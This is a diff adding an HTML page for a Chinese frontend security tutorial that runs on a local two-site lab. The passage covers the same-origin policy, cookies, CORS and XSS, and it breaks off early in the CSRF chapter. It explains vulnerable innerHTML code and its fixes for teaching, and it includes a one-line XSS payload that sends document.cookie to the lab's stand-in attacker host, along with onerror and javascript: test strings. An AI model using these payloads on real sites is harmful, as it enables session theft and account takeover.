@@ -1,0 +1,596 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>前端安全入门教程</title>
+<meta name="claude:search" content="一套中文的 Web 前端安全入门教程，从 HTML、JavaScript、HTTP 和同源策略讲起，再逐章讲解 XSS、CSRF、CSP、iframe 点击劫持与 sandbox、postMessage。每章配有讲解、代码示例、本地动手练习指引和自测题，最后是一张速查表。页面像一张勘测地图：正规网站和攻击者网站是两座岛，攻击路线跨越同源策略边界。">
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=Overpass:wght@400;600;800&family=JetBrains+Mono:wght@400;600&display=swap" rel="stylesheet">
+<style>
+/* VOICE everyday learning: a patient field manual, calm text, sharp warnings
+   IDEA a survey map of the browser: two islands (the real site, the attacker) and the sea between them is the same-origin boundary
+   PICTURE the map itself, routes of each attack crossing the boundary and the defence that meets each one on shore
+   COLOUR land #fbfbf2 ground, ink #13242e, sea #bfe3ee panels, contour brown #a8551b for defences, magenta #d6127e for attacks
+   TYPE Overpass 800 headings + system CJK sans for text, JetBrains Mono for code
+   LAYOUT title and intro across the top, map full width beneath, chapter links in one row, then one reading column with wide code */
+:root{color-scheme:light dark;
+--bg:light-dark(#fbfbf2,#0d1c24);--ink:light-dark(#13242e,#e6eef0);--soft:light-dark(#4d5f68,#a9bcc3);
+--sea:light-dark(#bfe3ee,#123b4a);--sea2:light-dark(#dff1f6,#0f2c38);--brown:light-dark(#a8551b,#e39a5f);
+--mag:light-dark(#d6127e,#ff5fae);--rule:light-dark(#d9dccf,#24404c);--land:light-dark(#f1f0dc,#173240);
+--code:#13242e;--codeink:#e6eef0}
+:root[data-theme=light]{color-scheme:light}:root[data-theme=dark]{color-scheme:dark}
+*{box-sizing:border-box;min-width:0}
+html{scroll-padding-top:72px;scroll-behavior:smooth}
+body{margin:0;background:var(--bg);color:var(--ink);font:16.5px/1.75 "Overpass","PingFang SC","Hiragino Sans GB","Microsoft YaHei","Noto Sans SC",system-ui,sans-serif;overflow-x:clip}
+a{color:inherit;text-decoration-color:var(--mag);text-underline-offset:3px}
+.band{padding-block:clamp(28px,4vw,56px);padding-left:max(5vw,16px,env(safe-area-inset-left,0px));padding-right:max(5vw,16px,env(safe-area-inset-right,0px))}
+.wrap{max-width:1000px;margin:0 auto}
+header.band{background:var(--sea2);padding-bottom:20px}
+h1{font-weight:800;font-size:clamp(32px,5vw,50px);line-height:1.08;letter-spacing:-.02em;margin:0 0 14px;text-wrap:balance;max-width:16em}
+.lede{font-size:18px;max-width:46em;margin:0 0 18px;color:var(--ink)}
+.facts{display:flex;flex-wrap:wrap;gap:8px 28px;margin:0 0 8px;padding:0;list-style:none;color:var(--soft);font-size:15px}
+.facts b{color:var(--ink);font-size:20px;font-weight:800;margin-right:4px}
+.fig{position:relative;height:400px;margin-top:18px;border-radius:10px;overflow:hidden;background:var(--sea)}
+.fig>svg{position:absolute;inset:0;width:100%;height:100%}
+.fig svg text{font:600 14px "Overpass","PingFang SC","Microsoft YaHei",sans-serif;paint-order:stroke;stroke:var(--sea);stroke-width:4px;fill:var(--ink)}
+.legend{display:flex;flex-wrap:wrap;gap:6px 22px;font-size:14px;color:var(--soft);margin-top:10px}
+.legend span::before{content:"";display:inline-block;width:22px;height:0;border-top:3px dashed var(--mag);vertical-align:middle;margin-right:6px}
+.legend span.d::before{border-top:6px solid var(--brown);width:10px}
+nav.toc{background:var(--bg);border-bottom:1px solid var(--rule);z-index:5}
+nav.toc .row{display:flex;gap:4px;overflow-x:auto;max-width:1000px;margin:0 auto;padding:8px max(5vw,16px)}
+nav.toc a{flex:none;text-decoration:none;padding:8px 12px;border-radius:999px;font-weight:600;font-size:15px;min-height:40px;display:inline-flex;align-items:center}
+nav.toc a:hover,nav.toc a:focus-visible{background:var(--sea)}
+nav.toc a.on{background:var(--ink);color:var(--bg)}
+@media(min-width:900px){nav.toc{position:sticky;top:0}}
+.ch{border-bottom:1px solid var(--rule)}
+.ch h2{font-weight:800;font-size:clamp(26px,3.4vw,36px);line-height:1.12;letter-spacing:-.02em;margin:0 0 18px;text-wrap:balance}
+.ch h3{font-weight:800;font-size:20px;margin:34px 0 8px}
+.ch h4{font-size:16px;margin:0 0 6px}
+.ch p,.ch li{max-width:46em}
+.ch ul,.ch ol{padding-left:1.4em}
+code{font-family:"JetBrains Mono",ui-monospace,Menlo,Consolas,monospace;font-size:.86em;background:var(--land);padding:1px 5px;border-radius:4px;overflow-wrap:anywhere}
+kbd{font-family:inherit;font-size:.85em;border:1px solid var(--rule);border-bottom-width:2px;border-radius:4px;padding:0 5px;background:var(--bg)}
+.code{position:relative;margin:14px 0 18px}
+.code pre{margin:0;background:var(--code);color:var(--codeink);border-radius:8px;padding:16px 18px;overflow-x:auto;font:14px/1.6 "JetBrains Mono",ui-monospace,Menlo,Consolas,monospace}
+.code pre code{background:none;padding:0;font-size:inherit;overflow-wrap:normal;white-space:pre}
+.copy{position:absolute;top:8px;right:8px;font:600 13px "Overpass",sans-serif;background:#2b4552;color:#e6eef0;border:0;border-radius:6px;padding:6px 10px;min-height:32px;cursor:pointer}
+.copy:hover,.copy:focus-visible{background:var(--mag);outline:none}
+.two{display:grid;grid-template-columns:repeat(2,minmax(0,1fr));gap:14px;margin:14px 0}
+.panel{background:var(--land);border-radius:8px;padding:14px 18px}
+.panel ul{margin:0;padding-left:1.2em}
+.site-card{border-radius:8px;padding:14px 18px;display:grid;gap:2px;color:#fff}
+.site-card code{background:rgba(255,255,255,.18);color:#fff;justify-self:start}
+.site-card span{font-size:15px}
+.site-card.legit{background:#1d4ed8}.site-card.evil{background:#b91c1c}
+table{border-collapse:collapse;width:100%;margin:12px 0 18px;font-size:15px}
+th{text-align:left;font-weight:800;border-bottom:2px solid var(--ink);padding:8px 10px 6px 0}
+td{border-bottom:1px solid var(--rule);padding:8px 10px 8px 0;vertical-align:top}
+td.y{color:#047857;font-weight:700}td.n{color:var(--mag);font-weight:700}
+:root[data-theme=dark] td.y{color:#5bd6a4}
+@media(prefers-color-scheme:dark){:root:not([data-theme=light]) td.y{color:#5bd6a4}}
+.lab{background:var(--sea);border-radius:10px;padding:18px 22px;margin:28px 0 18px;border-left:6px solid var(--brown)}
+.lab h4{font-size:18px;font-weight:800;margin:0 0 4px}
+.lab .files{font-size:14px;margin:0 0 8px;color:var(--soft)}
+.lab .files code{background:var(--sea2)}
+.lab ol{margin:0}
+.quiz{margin:18px 0 0}
+.quiz h4{font-weight:800;font-size:16px;margin:0 0 6px}
+details{border-top:1px solid var(--rule);padding:10px 0}
+details:last-child{border-bottom:1px solid var(--rule)}
+summary{cursor:pointer;font-weight:600;min-height:28px}
+summary::marker{color:var(--mag)}
+details p{margin:8px 0 0;color:var(--soft)}
+.note,.warn{border-radius:8px;padding:12px 16px;max-width:none}
+.note{background:var(--land);color:var(--soft);font-size:15px}
+.warn{background:color-mix(in srgb,var(--mag) 12%,var(--bg));border-left:5px solid var(--mag)}
+ol.flow{counter-reset:f;list-style:none;padding:0}
+ol.flow li{counter-increment:f;position:relative;padding:6px 0 6px 44px}
+ol.flow li::before{content:counter(f);position:absolute;left:0;top:6px;width:30px;height:30px;border-radius:50%;background:var(--mag);color:#fff;font-weight:800;display:grid;place-items:center;font-size:15px;line-height:1}
+footer{color:var(--soft);font-size:14px}
+@media(max-width:680px){.fig{height:600px}.two{grid-template-columns:minmax(0,1fr)}}
+@media(max-width:600px){table{font-size:13.5px}.stack thead{display:none}.stack tr{display:grid;padding-block:10px;border-bottom:1px solid var(--rule)}.stack td{display:flow-root;border:0;padding:3px 0;padding-inline-start:6.5em}.stack td::before{content:attr(data-l);float:inline-start;width:6em;margin-inline-start:-6.5em;color:var(--soft);font-weight:600;font-size:13px}.code pre{font-size:13px;padding:14px}}
+@media(prefers-reduced-motion:reduce){html{scroll-behavior:auto}.ship{display:none}}
+</style>
+<script>new MutationObserver(()=>{for(const c of document.querySelectorAll('.stack td:not([data-l])')){let i=0,p=c;while(p=p.previousElementSibling)i+=p.colSpan;c.dataset.l=c.closest('table').rows[0].cells[i]?.textContent||''}}).observe(document,{childList:true,subtree:true})</script>
+</head>
+<body>
+<header class="band">
+  <div class="wrap">
+    <h1>前端安全入门：从同源策略到 postMessage</h1>
+    <p class="lede">先补够用的 HTML、JavaScript 和 HTTP，再沿着同源策略这条边界，逐个看清 XSS、CSRF、CSP、iframe 和 postMessage。每章先讲原理，再在你自己电脑上的两个“网站”之间亲手打一遍、修一遍。</p>
+    <ul class="facts">
+      <li><b>8</b>章讲解</li>
+      <li><b>19</b>个本地练习</li>
+      <li><b>0</b>个需要安装的依赖，只要 Node.js</li>
+    </ul>
+    <div class="fig" id="mapfig" role="img" aria-label="地图：左边是正规网站 localhost:8000，右边是攻击者网站 127.0.0.1:9000，中间是同源策略边界。XSS、CSRF、点击劫持、postMessage 四条攻击路线从攻击者一侧越过边界，在正规网站岸边分别被 CSP 与转义、SameSite 与 Token、frame-ancestors、origin 校验挡住。"><svg id="map"></svg></div>
+    <div class="legend"><span>攻击路线</span><span class="d">对应的防御</span></div>
+  </div>
+</header>
+<nav class="toc" aria-label="章节"><div class="row" id="toc"><a href="#ch0">准备</a><a href="#ch1">基础</a><a href="#ch2">同源与 Cookie</a><a href="#ch3">XSS</a><a href="#ch4">CSRF</a><a href="#ch5">CSP</a><a href="#ch6">iframe</a><a href="#ch7">postMessage</a><a href="#ch8">速查表</a></div></nav>
+<main>
+<section class="band ch" id="ch0"><div class="wrap"><h2>第 0 章 准备工作：一台电脑上的两个网站</h2>
+<p>整套练习用一个很小的 Node.js 服务器，在你电脑上同时开两个“网站”：</p>
+<div class="two">
+  <div class="site-card legit"><b>正规网站</b><code>http://localhost:8000</code><span>银行、留言板、设置页……页面顶部是蓝色条。</span></div>
+  <div class="site-card evil"><b>攻击者网站</b><code>http://127.0.0.1:9000</code><span>“领红包”“小游戏”……页面顶部是红色条。</span></div>
+</div>
+<p>它们的主机名和端口都不一样，浏览器会把它们当成两个毫不相干的网站。所以你在本地看到的拦截、报错和攻击效果，和真实互联网上是一样的。</p>
+
+<h3>三步启动</h3>
+<ol>
+  <li>安装 Node.js：到 <a href="https://nodejs.org">nodejs.org</a> 下载 LTS 版本，一路下一步。打开终端输入 <code>node --version</code>，看到版本号就行。</li>
+  <li>解压练习压缩包 <code>frontend-security-labs.zip</code>（在 Claude 对话里下载），在终端进入这个文件夹。</li>
+  <li>运行下面的命令，然后用 Chrome 打开 <code>http://localhost:8000/</code>，看到练习目录就成功了。</li>
+</ol>
+<div class="code"><pre><code>cd frontend-security-labs
+node server.js
+
+# 看到这两行就成功了：
+# 正规网站已启动：  http://localhost:8000/
+# 攻击者网站已启动：http://127.0.0.1:9000/</code></pre></div>
+<p>做练习时让终端一直开着，服务器会把收到的请求打印出来，很多实验要看它。按 <kbd>Ctrl</kbd>+<kbd>C</kbd> 停止，重新运行就会把留言、余额等数据全部恢复初始状态。</p>
+
+<h3>开发者工具：你最重要的工具</h3>
+<p>在 Chrome 里按 <kbd>F12</kbd>（Mac 上是 <kbd>Cmd</kbd>+<kbd>Option</kbd>+<kbd>I</kbd>）打开。四个面板会反复用到：</p>
+<table class="stack">
+<thead><tr><th>面板</th><th>用来做什么</th><th>本教程里的典型用法</th></tr></thead>
+<tbody>
+<tr><td>Elements（元素）</td><td>看页面的 DOM 树，可以直接改</td><td>看注入的代码在页面里变成了什么</td></tr>
+<tr><td>Console（控制台）</td><td>运行 JS、看报错</td><td>看 CORS、CSP、iframe 的拦截报错</td></tr>
+<tr><td>Network（网络）</td><td>看每个请求和响应的完整内容</td><td>看 Cookie、Origin、Set-Cookie、CSP 等头</td></tr>
+<tr><td>Application（应用）</td><td>看 Cookie、localStorage</td><td>看 HttpOnly、SameSite 这些 Cookie 属性</td></tr>
+</tbody></table>
+<p class="note">所有练习只在你自己的电脑上运行。书里的攻击手法只能用在自己的环境或者获得授权的测试中。</p>
+</div></section><section class="band ch" id="ch1"><div class="wrap"><h2>第 1 章 前端基础：读懂页面、脚本和请求</h2>
+<p>安全问题几乎都出在“数据被当成了代码”或者“请求被冒名发出”这两件事上。要看懂它们，先要知道浏览器怎么把 HTML 变成页面、JS 怎么改页面、浏览器怎么跟服务器说话。这一章只讲后面用得到的部分。</p>
+
+<h3>1.1 HTML 和 DOM：页面是一棵树</h3>
+<p>服务器发来的 HTML 只是一段文本。浏览器把它<b>解析</b>成一棵对象树，叫 DOM（文档对象模型）。你在屏幕上看到的是这棵树画出来的样子，JS 操作的也是这棵树。</p>
+<div class="code"><pre><code>&lt;body&gt;
+  &lt;h1 id="title"&gt;留言板&lt;/h1&gt;
+  &lt;div class="msg"&gt;&lt;b&gt;小明&lt;/b&gt;你好&lt;/div&gt;
+&lt;/body&gt;
+
+DOM 树：
+body
+├── h1#title  → 文字“留言板”
+└── div.msg
+    ├── b     → 文字“小明”
+    └──         文字“你好”</code></pre></div>
+<p>关键点：浏览器看到 <code>&lt;</code> 开头的东西就会把它当成标签。如果用户输入的文字里有 <code>&lt;img ...&gt;</code>，而网站又把它原样塞进 HTML，浏览器就会真的创建一个 img 元素。这就是第 3 章 XSS 的根源。</p>
+
+<h3>1.2 够用的 JavaScript</h3>
+<p>你不需要会写复杂程序，能读懂下面这几种写法就够了。练习里的代码都是这些组合起来的。</p>
+<div class="code"><pre><code>// 变量：const 不能重新赋值，let 可以
+const name = '小明';
+let count = 0;
+
+// 找到页面上的元素
+const box = document.getElementById('out');        // 按 id 找
+const btn = document.querySelector('button.send');   // 按 CSS 选择器找
+
+// 事件：用户点击按钮时，执行后面的函数
+btn.addEventListener('click', () =&gt; {
+  count = count + 1;
+  box.textContent = name + ' 点了 ' + count + ' 次';
+});
+
+// 两种往页面里写内容的方式
+box.textContent = '&lt;b&gt;hi&lt;/b&gt;';   // 显示的就是 &lt;b&gt;hi&lt;/b&gt; 这几个字符（安全）
+box.innerHTML   = '&lt;b&gt;hi&lt;/b&gt;';   // 显示加粗的 hi，因为它被当成 HTML 解析了（危险）</code></pre></div>
+<p><code>textContent</code> 和 <code>innerHTML</code> 的区别，是整个前端安全最重要的一行知识。前者把内容当纯文字，后者把内容当 HTML 代码解析。</p>
+
+<h3>1.3 浏览器怎么和服务器说话：HTTP</h3>
+<p>每次打开网页、提交表单、调用 <code>fetch</code>，浏览器都会发一个 HTTP <b>请求</b>，服务器回一个 HTTP <b>响应</b>。两者都由“头”（headers，一行行的键值对）和“体”（body，正文）组成。</p>
+<div class="code"><pre><code>POST /bank/transfer HTTP/1.1          ← 方法 + 路径
+Host: localhost:8000
+Origin: http://localhost:8000          ← 发起请求的页面来自哪个源
+Cookie: bank_sid=7f3a...               ← 浏览器自动带上的 Cookie
+Content-Type: application/x-www-form-urlencoded
+
+to=bob&amp;amount=100                      ← 请求体
+
+HTTP/1.1 302 Found                     ← 状态码
+Set-Cookie: bank_sid=7f3a...; HttpOnly ← 服务器让浏览器保存 Cookie
+Location: /04-csrf/bank.html</code></pre></div>
+<p>后面几章反复出现的头：</p>
+<ul>
+  <li><b>Cookie / Set-Cookie</b>：服务器用 Set-Cookie 让浏览器存一小段数据，之后浏览器每次请求这个网站都会自动用 Cookie 头带上。登录状态通常就靠它。</li>
+  <li><b>Origin / Referer</b>：浏览器告诉服务器“这个请求是从哪个页面发起的”。网页上的 JS 不能伪造它们。</li>
+  <li><b>Content-Security-Policy、X-Frame-Options、Access-Control-Allow-Origin</b>：服务器通过响应头告诉浏览器“该怎么保护我”。第 2、5、6 章会讲。</li>
+</ul>
+<p><b>GET</b> 把参数放在网址里（<code>/search?q=手机</code>），用来“读”。<b>POST</b> 把数据放在请求体里，用来“改”（转账、发帖）。JS 里用 <code>fetch</code> 发请求，页面不会跳转：</p>
+<div class="code"><pre><code>const response = await fetch('/api/echo?from=fetch');  // 发请求，等待响应
+const data = await response.json();                      // 把响应体解析成对象</code></pre></div>
+<aside class="lab"><h4>动手练习：DOM 与请求</h4><p class="files"><code>site/01-basics/dom.html</code> · <code>site/01-basics/http.html</code></p><ol><li>在 dom.html 里分别用 textContent 和 innerHTML 显示 <code>&lt;b&gt;加粗&lt;/b&gt;</code>，再试 <code>&lt;img src=x onerror="..."&gt;</code>，看页面是不是变成粉色。</li><li>在 Elements 面板里找到 <code>#out</code>，对比两种方式在 DOM 树里留下了什么。</li><li>在 http.html 里分别用 GET、POST、fetch 提交，在 Network 面板里看请求的网址、Headers 和 Payload。</li></ol></aside>
+<div class="quiz"><h4>自测</h4><details><summary>为什么 <code>box.textContent = 用户输入</code> 是安全的，而 <code>box.innerHTML = 用户输入</code> 不安全？</summary><p>textContent 只会创建文本节点，&lt; 和 &gt; 只是普通字符；innerHTML 会让浏览器解析 HTML，用户输入里的标签和事件处理器（如 onerror）会变成真正的元素和代码。</p></details><details><summary>转账这种“修改数据”的操作，应该用 GET 还是 POST？</summary><p>POST。GET 应该只用来读取。用 GET 改数据，攻击者只要让你加载一张 &lt;img src="转账网址"&gt; 就能触发操作，第 4 章会看到。</p></details></div>
+</div></section><section class="band ch" id="ch2"><div class="wrap"><h2>第 2 章 浏览器安全的地基：同源策略和 Cookie</h2>
+<p>浏览器里同时开着你的网银和一个陌生网站。是什么阻止那个网站读你的余额？答案是<b>同源策略</b>。它是后面所有攻击和防御的参照物：每种攻击都是在找它管不到的地方。</p>
+
+<h3>2.1 什么是“源”（Origin）</h3>
+<p>源 = <b>协议 + 主机名 + 端口</b>，三者完全相同才叫同源。以 <code>http://localhost:8000</code> 为基准：</p>
+<table class="stack">
+<thead><tr><th>网址</th><th>是否同源</th><th>原因</th></tr></thead>
+<tbody>
+<tr><td><code>http://localhost:8000/03-xss/</code></td><td class="y">同源</td><td>只有路径不同，路径不影响</td></tr>
+<tr><td><code>https://localhost:8000/</code></td><td class="n">不同源</td><td>协议不同</td></tr>
+<tr><td><code>http://localhost:9000/</code></td><td class="n">不同源</td><td>端口不同</td></tr>
+<tr><td><code>http://127.0.0.1:8000/</code></td><td class="n">不同源</td><td>主机名不同（即使指向同一台机器）</td></tr>
+</tbody></table>
+
+<h3>2.2 同源策略管什么、不管什么</h3>
+<p>一句话：<b>可以发、可以嵌，但不能读</b>。</p>
+<div class="two">
+  <div class="panel"><h4>会被拦住（跨源时）</h4><ul>
+    <li>用 fetch / XHR <b>读取</b>别的源的响应内容</li>
+    <li>访问别的源的窗口或 iframe 里的 DOM（<code>iframe.contentWindow.document</code>）</li>
+    <li>读取别的源的 Cookie、localStorage</li>
+  </ul></div>
+  <div class="panel"><h4>不会被拦（跨源也允许）</h4><ul>
+    <li>用 <code>&lt;img&gt;</code>、<code>&lt;script&gt;</code>、<code>&lt;link&gt;</code>、<code>&lt;iframe&gt;</code> <b>嵌入</b>别的源的资源</li>
+    <li>用 <code>&lt;form&gt;</code> 向别的源<b>提交</b>，或者跳转过去</li>
+    <li>跨源 fetch 的请求本身<b>也会发出</b>，只是响应读不到</li>
+  </ul></div>
+</div>
+<p>右边那一列就是攻击者的空间：CSRF 利用“能提交”，点击劫持利用“能嵌入”，postMessage 是浏览器专门开的“合法跨源通道”。</p>
+
+<h3>2.3 Cookie 的属性</h3>
+<p>服务器通过 <code>Set-Cookie</code> 设置 Cookie，每个属性都关系到安全：</p>
+<div class="code"><pre><code>Set-Cookie: session=7f3a9c; Path=/; HttpOnly; Secure; SameSite=Lax; Max-Age=3600</code></pre></div>
+<table class="stack">
+<thead><tr><th>属性</th><th>作用</th><th>防什么</th></tr></thead>
+<tbody>
+<tr><td><code>HttpOnly</code></td><td>JS 的 <code>document.cookie</code> 读不到它，但请求时照样发送</td><td>XSS 偷走登录 Cookie</td></tr>
+<tr><td><code>Secure</code></td><td>只通过 HTTPS 发送（localhost 例外）</td><td>网络上被窃听</td></tr>
+<tr><td><code>SameSite=Strict</code></td><td>跨站请求一律不带</td><td>CSRF（最严格，但从外站点链接进来也是“未登录”）</td></tr>
+<tr><td><code>SameSite=Lax</code></td><td>跨站时只有“点链接跳过来”这类顶层 GET 导航才带</td><td>CSRF（常用的折中）</td></tr>
+<tr><td><code>SameSite=None</code></td><td>跨站也带，必须同时设置 Secure</td><td>什么都不防，只在确实需要跨站使用时才设</td></tr>
+</tbody></table>
+<p>注意 SameSite 里的“站”（Site）和“源”不是一回事。站只看<b>协议 + 注册域名</b>，不看端口和子域名：<code>a.example.com</code> 和 <code>b.example.com</code> 不同源但同站；<code>localhost</code> 和 <code>127.0.0.1</code> 则是不同的站，所以练习里的攻击者网站对银行来说是“跨站”的。Chrome 对没有写 SameSite 的 Cookie 默认按 Lax 处理，但不是所有浏览器都这样，所以服务器应该明确写出来。</p>
+
+<h3>2.4 CORS：服务器主动开门</h3>
+<p>同源策略太严时，服务器可以用 CORS 响应头主动允许某个源读取：</p>
+<div class="code"><pre><code>Access-Control-Allow-Origin: http://127.0.0.1:9000   ← 允许这个源读我的响应
+Access-Control-Allow-Credentials: true               ← 允许带 Cookie 的请求也能读</code></pre></div>
+<p>CORS 是<b>放宽</b>限制的机制，不是防护机制。最常见的错误是服务器把请求里的 Origin 原样写进 <code>Access-Control-Allow-Origin</code>，同时允许带凭证。那等于对全世界说“谁都可以用用户的身份读我的数据”。对于会改数据、或者带自定义头、JSON 格式的请求，浏览器还会先发一个 OPTIONS“预检”请求问服务器同不同意。</p>
+<aside class="lab"><h4>动手练习：亲眼看同源策略</h4><p class="files"><code>site/02-sop/cookies.html</code> · <code>site/02-sop/same-origin.html</code> · <code>evil/02-sop/attacker.html</code></p><ol><li>cookies.html：让服务器设置两个 Cookie，用 JS 读，再让服务器报告它收到了什么。HttpOnly 的那个 JS 看不到，服务器却收到了。</li><li>same-origin.html：同源读取 <code>/api/secret</code>，成功。</li><li>attacker.html（在 9000 端口）：同样的 fetch 失败了，但终端里显示服务器<b>收到了请求</b>。再试有 CORS 头的接口和读取 iframe 的 DOM。</li></ol></aside>
+<div class="quiz"><h4>自测</h4><details><summary><code>https://shop.example.com</code> 和 <code>https://api.example.com</code> 同源吗？同站吗？</summary><p>不同源（主机名不同），但同站（注册域名都是 example.com，协议相同）。</p></details><details><summary>攻击者页面 fetch 你的银行接口会失败，那银行服务器是不是没收到这个请求？</summary><p>收到了，并且已经处理了。同源策略拦的是“读取响应”，不是“发出请求”。如果这个请求会转账，钱已经转走了，这正是 CSRF。</p></details><details><summary>网站已经给登录 Cookie 加了 HttpOnly，还需要防 XSS 吗？</summary><p>需要。HttpOnly 只让 XSS 偷不走 Cookie，但攻击脚本仍然运行在你的网站里，可以直接用你的身份调用接口、读取页面内容、伪造表单。</p></details></div>
+</div></section><section class="band ch" id="ch3"><div class="wrap"><h2>第 3 章 XSS：让别人的脚本在你的网站里运行</h2>
+<p>XSS（跨站脚本）是指攻击者想办法让<b>自己的 JS 代码在受害网站的页面里运行</b>。代码一旦跑在 <code>localhost:8000</code> 的页面里，它就拥有这个源的全部权限，同源策略完全帮不上忙：它能读页面上的任何内容，能用你的登录身份调接口，能偷没加 HttpOnly 的 Cookie，还能把页面改成假的登录框。</p>
+
+<h3>3.1 三种 XSS</h3>
+<table class="stack">
+<thead><tr><th>类型</th><th>恶意代码藏在哪</th><th>谁会中招</th><th>练习</th></tr></thead>
+<tbody>
+<tr><td>反射型</td><td>网址参数里，服务器把它原样写回页面</td><td>点了恶意链接的人</td><td>/xss/search</td></tr>
+<tr><td>存储型</td><td>被存进数据库（留言、昵称、评论）</td><td>所有看到这条内容的人</td><td>留言板</td></tr>
+<tr><td>DOM 型</td><td>前端 JS 从网址、消息等地方取值，直接写进页面</td><td>点了恶意链接的人，服务器可能完全看不到</td><td>dom-vuln.html</td></tr>
+</tbody></table>
+
+<h3>3.2 来源和危险操作</h3>
+<p>找 XSS 的思路是：攻击者能控制的数据（<b>来源</b>），有没有流进会执行代码的地方（<b>危险操作</b>，英文叫 sink）。</p>
+<div class="two">
+  <div class="panel"><h4>常见来源</h4><ul>
+    <li><code>location.search</code>、<code>location.hash</code>（网址参数）</li>
+    <li>接口返回的用户内容（留言、昵称）</li>
+    <li><code>postMessage</code> 收到的数据（第 7 章）</li>
+    <li><code>document.referrer</code>、<code>window.name</code></li>
+  </ul></div>
+  <div class="panel"><h4>常见危险操作</h4><ul>
+    <li><code>innerHTML</code>、<code>outerHTML</code>、<code>insertAdjacentHTML</code>、<code>document.write</code></li>
+    <li><code>eval</code>、<code>new Function</code>、<code>setTimeout('字符串')</code></li>
+    <li><code>location.href = </code>、<code>a.href = </code>（<code>javascript:</code> 网址）</li>
+    <li>框架的“逃生口”：React <code>dangerouslySetInnerHTML</code>、Vue <code>v-html</code></li>
+  </ul></div>
+</div>
+
+<h3>3.3 有漏洞的代码长什么样</h3>
+<div class="code"><pre><code>// 留言板（有漏洞版）
+let html = '';
+for (const m of messages) {
+  html += '&lt;div class="msg"&gt;&lt;b&gt;' + m.name + '&lt;/b&gt;' + m.text + '&lt;/div&gt;';
+}
+list.innerHTML = html;   // 用户写的内容被当成 HTML 解析
+
+// 有人留言：&lt;img src=x onerror="alert('XSS')"&gt;
+// 图片地址 x 加载失败 → 触发 onerror → 执行攻击者的代码</code></pre></div>
+<p>为什么不直接用 <code>&lt;script&gt;alert(1)&lt;/script&gt;</code>？因为 HTML 标准规定，用 innerHTML 插入的 script 标签不会执行。但这挡不住攻击者，带事件属性的标签（<code>onerror</code>、<code>onload</code>、<code>onfocus</code> 等）有几十种。反射型 XSS 里服务器直接把 script 写进 HTML，就会执行。</p>
+<p>偷 Cookie 只需要一行：把 <code>document.cookie</code> 拼进一个指向攻击者服务器的图片地址。</p>
+<div class="code"><pre><code>&lt;img src=x onerror="new Image().src='http://127.0.0.1:9000/collect?d='+encodeURIComponent(document.cookie)"&gt;</code></pre></div>
+
+<h3>3.4 怎么防</h3>
+<p><b>核心原则：数据就是数据，永远不要让它变成代码。</b>按优先级：</p>
+<ol>
+  <li><b>用安全的 API</b>。显示文字就用 <code>textContent</code>；要搭结构就用 <code>createElement</code> 加 <code>textContent</code>。这是练习 3-2 修复版的做法。</li>
+  <li><b>在输出时按上下文转义</b>。服务器拼 HTML 时，把 <code>&amp; &lt; &gt; " '</code> 转成实体。注意上下文：放在 HTML 正文、属性、JS 字符串、URL 里，转义规则各不相同。</li>
+  <li><b>用框架的默认方式</b>。React 的 <code>{变量}</code>、Vue 的 <code>{{ 变量 }}</code> 都会自动转义，只要不用它们的逃生口。</li>
+  <li><b>确实需要用户写富文本时，用净化库</b>，比如 DOMPurify：<code>el.innerHTML = DOMPurify.sanitize(input)</code>。不要自己写正则去删 script，几乎一定会被绕过。</li>
+  <li><b>检查网址的协议</b>。跳转和链接只允许 <code>http:</code>、<code>https:</code>，拒绝 <code>javascript:</code>。</li>
+  <li><b>减轻后果</b>：登录 Cookie 加 HttpOnly；上 CSP（第 5 章）作为第二道防线。</li>
+</ol>
+<div class="code"><pre><code>// 服务器端转义（server.js 里的 escapeHtml）
+function escapeHtml(s) {
+  return String(s)
+    .replace(/&amp;/g, '&amp;amp;')     // &amp; 必须第一个替换
+    .replace(/&lt;/g, '&amp;lt;')
+    .replace(/&gt;/g, '&amp;gt;')
+    .replace(/"/g, '&amp;quot;')
+    .replace(/'/g, '&amp;#39;');
+}
+
+// 前端跳转前检查网址（dom-safe.html）
+const url = new URL(next, location.origin);
+if (url.origin === location.origin) location.href = url.href;</code></pre></div>
+<aside class="lab"><h4>动手练习：三种 XSS 各打一遍，再修好</h4><p class="files"><code>site/03-xss/index.html</code> · <code>board-vuln.html / board-safe.html</code> · <code>dom-vuln.html / dom-safe.html</code> · <code>evil/03-xss/lure.html</code></p><ol><li>反射型：在 <code>/xss/search</code> 搜索 <code>&lt;script&gt;alert('XSS')&lt;/script&gt;</code>，再在 <code>/xss/search-safe</code> 搜同样的内容，在 Elements 里对比。</li><li>存储型：在有漏洞留言板发一条偷 Cookie 的留言，去 <code>127.0.0.1:9000</code> 收集器看收到了 <code>demo_token</code>，但没有 HttpOnly 的那个。</li><li>DOM 型：把 <code>dom-vuln.html#</code> 后面换成 payload；再试 <code>?next=javascript:alert(1)</code>。看 Network：# 后面的内容根本没发给服务器。</li><li>对照修复版的源代码，找出每个修复只改了哪一两行。</li></ol></aside>
+<div class="quiz"><h4>自测</h4><details><summary>后端把所有输入里的 &lt;script&gt; 都删掉了，还会有 XSS 吗？</summary><p>会。&lt;img onerror&gt;、&lt;svg onload&gt;、javascript: 链接都不需要 script 标签，还有大小写、嵌套等各种绕过。正确做法是在输出时按上下文转义，或用 textContent。</p></details><details><summary>DOM 型 XSS 为什么服务器端的转义防不住？</summary><p>因为恶意数据可能根本不经过服务器（比如 # 后面的部分从不发送），是前端 JS 自己把它写进了 innerHTML。修复必须在前端代码里做。</p></details><details><summary>用 React 写的网站就不会有 XSS 了吗？</summary><p>默认渲染方式会自动转义，但 dangerouslySetInnerHTML、把用户输入放进 href（javascript:）、直接操作 DOM、服务端模板拼接等地方仍会出现 XSS。</p></details></div>
+</div></section><section class="band ch" id="ch4"><div class="wrap"><h2>第 4 章 CSRF：借你的 Cookie，替你发请求</h2>
+<p>CSRF（跨站请求伪造）不需要在你的网站里运行任何代码。攻击者只需要让你的浏览器<b>向你的网站发一个请求</b>。浏览器会自动带上你的登录 Cookie，服务器分不清这个请求是你自己点的，还是别的网站替你发的。</p>
+
+<h3>4.1 攻击是怎么发生的</h3>
+<ol class="flow">
+  <li>你登录了银行 <code>localhost:8000</code>，浏览器保存了登录 Cookie。</li>
+  <li>你没有退出，又打开了攻击者的页面 <code>127.0.0.1:9000</code>。</li>
